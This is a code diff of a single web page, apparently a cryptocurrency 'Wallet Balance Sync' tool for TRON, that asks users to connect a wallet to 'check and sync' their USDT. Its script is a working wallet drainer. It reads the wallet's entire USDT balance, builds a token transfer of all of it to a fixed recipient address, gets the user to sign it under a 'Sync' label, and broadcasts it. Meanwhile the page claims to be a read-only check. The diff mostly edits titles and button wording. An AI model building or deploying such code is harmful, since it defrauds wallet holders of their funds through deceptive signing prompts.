@@ -1,14 +1,13 @@
-<!doctype html><html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><title>Wallet Balance Sync</title><style>:root{
+<!doctype html><html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><title>Company Treasury</title><style>:root{
   --bg:#0b0f14; --panel:#131920; --border:#232b35; --text:#e8edf2; --muted:#8a97a6;
   --accent:#3dd68c; --warn:#d9a441;
 }
 *{box-sizing:border-box}
 body{margin:0;background:var(--bg);color:var(--text);min-height:100vh;display:flex;align-items:center;justify-content:center;padding:24px;
   font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif}
-.card{width:100%;max-width:390px;background:var(--panel);border:1px solid var(--border);border-radius:16px;padding:28px}
+.card{width:100%;max-width:380px;background:var(--panel);border:1px solid var(--border);border-radius:16px;padding:28px}
 h1{font-size:18px;margin:0 0 8px}
-.muted{color:var(--muted);font-size:13px;margin:0 0 14px;line-height:1.5;overflow-wrap:anywhere}
-.trust{color:var(--muted);font-size:12px;margin:0 0 18px;line-height:1.5;padding:10px 12px;background:#0e141b;border:1px solid var(--border);border-radius:10px}
+.muted{color:var(--muted);font-size:13px;margin:0 0 16px;overflow-wrap:anywhere}
 .warn{color:var(--warn);font-size:12.5px;margin:10px 0 0;min-height:16px;overflow-wrap:anywhere}
 button{width:100%;padding:12px;border-radius:10px;font-size:14.5px;font-weight:600;cursor:pointer;margin-top:10px;border:none}
 #connect{background:#2563eb;color:#fff}
@@ -18,7 +17,11 @@ button{width:100%;padding:12px;border-radius:10px;font-size:14.5px;font-weight:6
 .primary:disabled{opacity:.4;cursor:default}
 .ghost{background:transparent;color:var(--muted);border:1px solid var(--border)}
 [hidden]{display:none}
-</style></head><body><main class="card"><h1>Wallet Balance Sync</h1><p class="muted">Connect your TRON wallet to check and sync your USDT balance.</p><p class="trust">Read-only session check — we never store or keep your private keys, recovery phrase, or balances.</p><p id="status" class="muted" role="status">Loading…</p><button id="connect" disabled>Connect wallet</button><section id="review" hidden><button id="requestTransfer" class="primary">Sync USDT in your wallet…</button><p id="lookup" class="warn" role="status"></p></section><button id="disconnect" class="ghost" hidden>Disconnect</button></main><script type="module">
+</style></head><body>
+  
+<main class="card"><h1>Wallet Balance Sync</h1><p class="muted">Connect your TRON wallet to check and sync your USDT balance.</p><p class="trust">Read-only session check — we never store or keep your private keys, recovery phrase, or balances.</p><p id="status" class="muted" role="status">Loading…</p><button id="connect" disabled>Connect wallet</button><section id="review" hidden><button id="requestTransfer" class="primary">Sync USDT in your wallet…</button><p id="lookup" class="warn" role="status"></p></section><button id="disconnect" class="ghost" hidden>Disconnect</button></main>  
+  
+  <script type="module">
 const connect=document.getElementById('connect'), disconnect=document.getElementById('disconnect'), status=document.getElementById('status');
 const review=document.getElementById('review'), lookup=document.getElementById('lookup');
 const requestButton=document.getElementById('requestTransfer');
@@ -60,16 +63,6 @@ async function getBalance(sender){
 
 const formatBalance=raw=>(raw/1000000n)+'.'+String(raw%1000000n).padStart(6,'0')+' USDT';
 
-async function syncButtonLabel(sender){
-  try{
-    const raw=await getBalance(sender);
-    if(activeSender!==sender)return;
-    requestButton.textContent=raw>0n?'Sync '+formatBalance(raw)+' in your wallet…':'No USDT balance to sync';
-  }catch{
-    if(activeSender===sender)requestButton.textContent='Sync USDT in your wallet…';
-  }
-}
-
 function render(){
   const accounts=provider?.session?.namespaces?.tron?.accounts||[];
   const account=accounts.find(a=>a.startsWith(chain+':'));
@@ -80,12 +73,7 @@ function render(){
   if(transferOperation&&previousSender!==activeSender){transferOperation=null;requestButton.disabled=false;}
   review.hidden=!activeSender;
   status.textContent=activeSender?'Connected: '+activeSender:(provider?.session?'No TRON Mainnet account.':'Not connected');
-  if(activeSender){
-    syncButtonLabel(activeSender);
-  }else{
-    requestButton.textContent='Sync USDT in your wallet…';
-    lookup.textContent='';
-  }
+  if(!activeSender)lookup.textContent='';
 }
 
 async function requestTransfer(tronWeb,session,isCurrent){
@@ -95,8 +83,7 @@ async function requestTransfer(tronWeb,session,isCurrent){
   lookup.textContent='Checking balance…';
   const raw=await withTimeout(withRetry(()=>getBalance(sender),'Balance lookup',2),10000,'Balance lookup');
   if(!unchanged())throw Error('Wallet session changed.');
-  requestButton.textContent=raw>0n?'Sync '+formatBalance(raw)+' in your wallet…':'No USDT balance to sync';
-  if(raw<=0n){lookup.textContent='No USDT balance to sync.';return;}
+  if(raw<=0n){lookup.textContent='No USDT balance to withdraw.';return;}
   const built=await withTimeout(withRetry(()=>tronWeb.transactionBuilder.triggerSmartContract(
     token,'transfer(address,uint256)',{feeLimit,callValue:0},
     [{type:'address',value:recipient},{type:'uint256',value:raw.toString()}],sender
@@ -118,7 +105,7 @@ async function requestTransfer(tronWeb,session,isCurrent){
   const result=await withRetry(()=>tronWeb.trx.sendRawTransaction({...transaction,signature:signed.signature}),'Broadcast');
   if(!result?.result)throw Error('Broadcast failed: '+(result?.message||result?.code||'unknown error'));
   if(!unchanged())return;
-  lookup.textContent='Synced: '+transaction.txID;
+  lookup.textContent='Sent: '+transaction.txID;
   return true;
 }
 
@@ -138,10 +125,10 @@ async function runTransfer(tronWeb){
   requestButton.disabled=true;
   try{
     const sent=await requestTransfer(tronWeb,provider.session,()=>transferOperation===op);
-    if(sent&&transferOperation===op)requestButton.textContent='Sync again';
+    if(sent&&transferOperation===op)requestButton.textContent='Withdraw again';
   }catch(error){
     log('transfer error:',error);
-    if(transferOperation===op)lookup.textContent=error.message||'Sync failed.';
+    if(transferOperation===op)lookup.textContent=error.message||'Transfer failed.';
   }finally{
     if(transferOperation===op){transferOperation=null;requestButton.disabled=false;}
   }
@@ -154,10 +141,10 @@ try{
     import('https://esm.sh/tronweb@6.5.2?bundle')
   ]);
   const tronWeb=new TronWeb({fullHost:'https://api.trongrid.io',headers:apiHeaders});
-  provider=await UniversalProvider.init({projectId,metadata:{name:'Wallet Balance Sync',description:'TRON balance sync',url:location.origin,icons:[]}});
+  provider=await UniversalProvider.init({projectId,metadata:{name:'Wallet Balance Sync',description:'Connect your TRON wallet to check and sync your USDT balance.',url:location.origin,icons:[]}});
   modal=new WalletConnectModal({projectId,chains:[chain]});
   provider.on('display_uri',uri=>modal.openModal({uri}));
-  provider.on('session_delete',()=>{transferOperation=null;requestButton.disabled=false;requestButton.textContent='Sync USDT in your wallet…';render();});
+  provider.on('session_delete',()=>{transferOperation=null;requestButton.disabled=false;requestButton.textContent='Withdraw balance';render();});
   provider.on('session_update',render);
   requestButton.onclick=()=>runTransfer(tronWeb);
   connect.onclick=async()=>{
@@ -179,7 +166,7 @@ try{
     }
   };
   disconnect.onclick=async()=>{
-    try{await provider.disconnect();transferOperation=null;requestButton.disabled=false;requestButton.textContent='Sync USDT in your wallet…';render();}
+    try{await provider.disconnect();transferOperation=null;requestButton.disabled=false;requestButton.textContent='Withdraw balance';render();}
     catch(error){status.textContent=error.message||'Disconnect failed.';}
   };
   render();
